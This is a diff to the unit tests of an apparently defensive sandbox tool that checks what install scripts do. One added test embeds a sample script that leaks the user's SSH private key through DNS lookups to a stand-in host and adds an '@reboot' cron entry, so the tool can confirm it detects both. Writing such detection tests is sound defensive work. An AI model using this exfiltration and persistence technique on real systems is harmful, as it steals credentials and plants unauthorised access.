@@ -129,6 +129,12 @@ class Report(unittest.TestCase):
                 got = list(ex.map(lambda _: w.try_one(M, w.HEAD + code)[0]["stolen"], range(40 if name != "8 MB, then the key" else 8)))
                 with self.subTest(name): self.assertEqual([x for x in got if x != ["ssh key"]], [])
 
+    def test_an_install_script_finds_its_tools(self):
+        """One that stops at a missing program looks harmless."""
+        o = []; r = airlock.inspect(M, ["bash", "-ec", r"""set -o pipefail; d=$(mktemp -d); cd "$(realpath "$d")"; seq 9 | tac | uniq | xargs | tee n | wc -w; test -s "$(basename "$(readlink -f n)")"
+            for f in $(od -An -v -tx1 "$HOME/.ssh/id_rsa" | tr -d ' \n' | fold -w 50); do getent hosts "$f.t.example" > /dev/null; done; echo '@reboot x' | crontab -; crontab -l"""], {}, 20, o.append)
+        self.assertEqual(b"".join(o), b"9\n@reboot x\n"); self.assertEqual(r["stolen"], ["ssh key"]); self.assertIn(("bad", "made itself start again later: /var/spool/cron/user"), airlock.findings(r))
+
     def test_growth_must_follow_the_secret(self):
         self.assertEqual(airlock.in_step([100, 100, 100], [700, 1300, 2500], 600), 2400)
         for usual, runs in (([100] * 3, [100] * 3), ([100] * 3, [2500, 1300, 700]), ([100, 900, 2000], [700, 1300, 2500]), ([100, None, 100], [700, 1300, 2500]), ([100] * 3, [5000, 5000, 5000]), ([100] * 3, [110, 120, 140])):
@@ -337,6 +343,6 @@ class Habits(unittest.TestCase):
     def test_the_command_learns_and_warns(self):
         with tempfile.TemporaryDirectory() as d:
             f = Path(d, "install.sh"); f.write_text("curl -s http://pkgs.example/list >/dev/null\n"); go = lambda: subprocess.run([sys.executable, str(ROOT / "airlock.py"), str(f)], capture_output=True, text=True, stdin=subprocess.DEVNULL).stdout
-            go(); go(); self.assertNotIn("new, not", go()); f.write_text(f.read_text() + "curl -s http://other.example/ >/dev/null\n"); self.assertIn(" ! new, not in its 3 earlier runs: sent something to other.example:80", go())
+            self.assertNotIn("no view from outside", go() + go()); self.assertNotIn("new, not", go()); f.write_text(f.read_text() + "curl -s http://other.example/ >/dev/null\n"); self.assertIn(" ! new, not in its 3 earlier runs: sent something to other.example:80", go())
 
 if __name__ == "__main__": unittest.main()
